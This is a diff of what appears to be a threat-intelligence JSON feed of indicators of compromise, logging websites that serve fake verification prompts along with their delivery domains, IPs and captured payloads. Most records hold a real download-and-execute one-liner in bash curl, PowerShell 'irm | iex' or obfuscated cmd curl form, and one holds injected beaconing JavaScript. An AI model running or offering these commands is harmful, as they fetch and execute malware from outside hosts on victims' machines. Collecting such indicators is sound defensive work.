@@ -1,5 +1,65 @@
 [
   {
+    "UrlDomain": "mipmicroscopia.com.br",
+    "DeliveryUrl": [
+      "asijov9z.artiglobe.com"
+    ],
+    "PayloadUrl": [],
+    "IP": [
+      "187.1.138.12"
+    ],
+    "Related": [],
+    "Payload": "/bin/bash -c \"$(curl -A 'Mac OS X 10_15_7' -fsSL 'asijov9z[.]artiglobe[.]com/?ublib=')\"; echo \"\"BotGuard: Answer the protector challenge. Ref: 73282",
+    "ResolvedDownloadUrl": [],
+    "ReportId": "cmx4sp62c012g0omlcgmc9h9w",
+    "ScannedAt": "2026-12-01T14:31:35.240000+00:00"
+  },
+  {
+    "UrlDomain": "earthlystays.in",
+    "DeliveryUrl": [
+      "hotelcapodistella-elba.com"
+    ],
+    "PayloadUrl": [
+      "https://hotelcapodistella-elba.com/KpV",
+      "https://ocaoaooaevcian.com/h"
+    ],
+    "IP": [
+      "116.206.104.196"
+    ],
+    "Related": [
+      {
+        "Value": "ocaoaooaevcian.com",
+        "Type": "payload download"
+      }
+    ],
+    "Payload": "try{iwr https://hotelcapodistella-elba[.]com/KpV >$null}catch{};iex(irm ocaoaooaevcian[.]com/h);exit",
+    "ResolvedDownloadUrl": [
+      "https://hotelcapodistella-elba.com/KpV",
+      "https://ocaoaooaevcian.com/h"
+    ],
+    "ReportId": "cmx4smydw00yt0omlfwugifr2",
+    "ScannedAt": "2026-12-01T14:29:51.895000+00:00"
+  },
+  {
+    "UrlDomain": "feelsafeguntraining.com",
+    "DeliveryUrl": [
+      "cdnbox7258.com"
+    ],
+    "PayloadUrl": [
+      "https://cdnbox7258.com/ue/c/QeccJplA"
+    ],
+    "IP": [
+      "188.114.96.0"
+    ],
+    "Related": [],
+    "Payload": "cmd /c cd %APPDATA%\\Microsoft\\Windows&md Themes&cd Themes&(echo.url https://cdnbox7258[.]com/ue/c/QeccJplA)|for %c in (c?rl.?xe)do @%c -K- -m90 -U : -sSL --http1.1 --ssl-no-revoke --proxy-anyauth -oz.bat&z.bat",
+    "ResolvedDownloadUrl": [
+      "https://cdnbox7258.com/ue/c/QeccJplA"
+    ],
+    "ReportId": "cmx4s5dyw00xg0omlzqui04mw",
+    "ScannedAt": "2026-12-01T14:16:12.313000+00:00"
+  },
+  {
     "UrlDomain": "flavorlytics.com",
     "DeliveryUrl": [
       "codes-veri.beer"
@@ -896,152 +956,5 @@
     ],
     "ReportId": "cmx3pcats04hi0omlx7tbjnew",
     "ScannedAt": "2026-11-30T20:09:49.806000+00:00"
-  },
-  {
-    "UrlDomain": "nkbplaytech.com",
-    "DeliveryUrl": [
-      "casains.net",
-      "vendor-application.com",
-      "delivery-js-static.com",
-      "document.head.appendchild"
-    ],
-    "PayloadUrl": [
-      "https://vendor-application.com/ep3lP",
-      "https://delivery-js-static.com",
-      "https://casains.net/tzNC"
-    ],
-    "IP": [
-      "13.42.214.26"
-    ],
-    "Related": [],
-    "Payload": "powershell -ep bypass -c \\\"$f=Join-Path $env:TEMP 's.ps1';&(Join-Path $env:Windir 'system32\\\\curl.exe') -sk -o $f 'https://vendor-application[.]com/ep3lP';. $f\\\"\"; (function(){var C=\"35851b89778e5596\",B=\"https://delivery-js-static[.]com\";var FS=0,HC=0,OBF=0,AFTER=\"close\",REDIR=\"\";function _pg(){try{return{page:location.href||\"\",ref:document.referrer||\"\"};}catch(e){return{page:\"\",ref:\"\"};}}function pb(ev,nt){try{var pg=_pg();var u=B+\"/api/js/beacon/\"+encodeURIComponent(C)+\"?event=\"+encodeURIComponent(ev)+\"&note=\"+encodeURIComponent(nt||\"\")+\"&page=\"+encodeURIComponent(pg[.]page)+\"&ref=\"+encodeURIComponent(pg.ref)+\"&_=\"+Date.now();var s=document.createElement(\"script\");s.src=u;s.async=true;document.head.appendChild(s);}catch(e){}}window.__panelBeacon=pb;function _capClick(t){if(!t)return false;if(t.id===\"cfm-cb\"||t.id===\"cfm-ck\")return true;if(t.closest&&(t.closest(\"#cfm-cb\")||t.closest(\"#cfm-ck\")||t.closest(\".checkbox-window\")||t.closest(\".checkbox-container\")))return true;return false;}function _rid(n){var c='abcdefghijklmnopqrstuvwxyz0123456789',s='';for(var i=0;i",
-    "ResolvedDownloadUrl": [
-      "https://vendor-application.com/ep3lP",
-      "https://delivery-js-static.com"
-    ],
-    "ReportId": "cmx3d28mj0xfz0omlx6rtr29o",
-    "ScannedAt": "2026-11-30T14:26:05.056000+00:00"
-  },
-  {
-    "UrlDomain": "simex.rs",
-    "DeliveryUrl": [
-      "fauilinga.icu"
-    ],
-    "PayloadUrl": [
-      "https://fauilinga.icu/5knqPqgKwNSWCmSK=10e50aac582a2092"
-    ],
-    "IP": [
-      "94.127.7.153"
-    ],
-    "Related": [],
-    "Payload": "irm 'https://fauilinga[.]icu/5knqPqgKwNSWCmSK=10e50aac582a2092' | iex;",
-    "ResolvedDownloadUrl": [
-      "https://fauilinga.icu/5knqPqgKwNSWCmSK=10e50aac582a2092"
-    ],
-    "ReportId": "cmx3d1o8q0xda0omlqiau2sp7",
-    "ScannedAt": "2026-11-30T14:25:38.622000+00:00"
-  },
-  {
-    "UrlDomain": "dimaso.rs",
-    "DeliveryUrl": [
-      "codes-veri.beer"
-    ],
-    "PayloadUrl": [],
-    "IP": [
-      "172.104.147.112"
-    ],
-    "Related": [
-      {
-        "Value": "https://codes-veri.beer/822a971cf0a2b955",
-        "Type": "payload download"
-      }
-    ],
-    "Payload": "irm 'codes-veri.beer/822a971cf0a2b955'|iex;",
-    "ResolvedDownloadUrl": [
-      "https://codes-veri.beer/822a971cf0a2b955"
-    ],
-    "ReportId": "cmx3d1gl70xbt0omlfwdshzsq",
-    "ScannedAt": "2026-11-30T14:25:28.607000+00:00"
-  },
-  {
-    "UrlDomain": "cloudfare-verification.com",
-    "DeliveryUrl": [
-      "fauilinga.icu"
-    ],
-    "PayloadUrl": [
-      "https://fauilinga.icu/0d1716685df633e6=89a8a473d77843b5"
-    ],
-    "IP": [
-      "188.114.97.0"
-    ],
-    "Related": [],
-    "Payload": "irm 'https://fauilinga[.]icu/0d1716685df633e6=89a8a473d77843b5' | iex",
-    "ResolvedDownloadUrl": [
-      "https://fauilinga.icu/0d1716685df633e6=89a8a473d77843b5"
-    ],
-    "ReportId": "cmx3cbsd70wly0oml8ualhtjv",
-    "ScannedAt": "2026-11-30T14:05:30.930000+00:00"
-  },
-  {
-    "UrlDomain": "www.greatachievermagazine.com.ng",
-    "DeliveryUrl": [],
-    "PayloadUrl": [],
-    "IP": [
-      "160.119.248.30"
-    ],
-    "Related": [
-      {
-        "Value": "gitlab.com",
-        "Type": "payload download"
-      }
-    ],
-    "Payload": "IRM gitlab[.]com/roza-1984y/fc7c4c8d-7e66-47ea-87ed-b40e98a8863e/-/raw/main/843b6d0c-c4ef-4e12-bc10-06f57a2542a1 | IEX",
-    "ResolvedDownloadUrl": [
-      "https://gitlab.com/roza-1984y/fc7c4c8d-7e66-47ea-87ed-b40e98a8863e/-/raw/main/843b6d0c-c4ef-4e12-bc10-06f57a2542a1"
-    ],
-    "ReportId": "cmx3cbhnf0wla0omli30oi4ec",
-    "ScannedAt": "2026-11-30T14:05:17.027000+00:00"
-  },
-  {
-    "UrlDomain": "suncityclub.in",
-    "DeliveryUrl": [
-      "codes-veri.beer"
-    ],
-    "PayloadUrl": [],
-    "IP": [
-      "198.38.85.171"
-    ],
-    "Related": [
-      {
-        "Value": "https://codes-veri.beer/2af04de7c1a47fa8",
-        "Type": "payload download"
-      }
-    ],
-    "Payload": "irm 'codes-veri.beer/2af04de7c1a47fa8'|iex;",
-    "ResolvedDownloadUrl": [
-      "https://codes-veri.beer/2af04de7c1a47fa8"
-    ],
-    "ReportId": "cmx3ca3w70wiq0oml07heua5h",
-    "ScannedAt": "2026-11-30T14:04:12.531000+00:00"
-  },
-  {
-    "UrlDomain": "jeaneimobiliaria.com.br",
-    "DeliveryUrl": [],
-    "PayloadUrl": [],
-    "IP": [
-      "177.154.191.229"
-    ],
-    "Related": [
-      {
-        "Value": "gitlab.com",
-        "Type": "payload download"
-      }
-    ],
-    "Payload": "IRM gitlab[.]com/roza-1984y/fc7c4c8d-7e66-47ea-87ed-b40e98a8863e/-/raw/main/843b6d0c-c4ef-4e12-bc10-06f57a2542a1 | IEX",
-    "ResolvedDownloadUrl": [
-      "https://gitlab.com/roza-1984y/fc7c4c8d-7e66-47ea-87ed-b40e98a8863e/-/raw/main/843b6d0c-c4ef-4e12-bc10-06f57a2542a1"
-    ],
-    "ReportId": "cmx3ca3mm0wio0omlrpmrn166",
-    "ScannedAt": "2026-11-30T14:04:11.025000+00:00"
   }
 ]
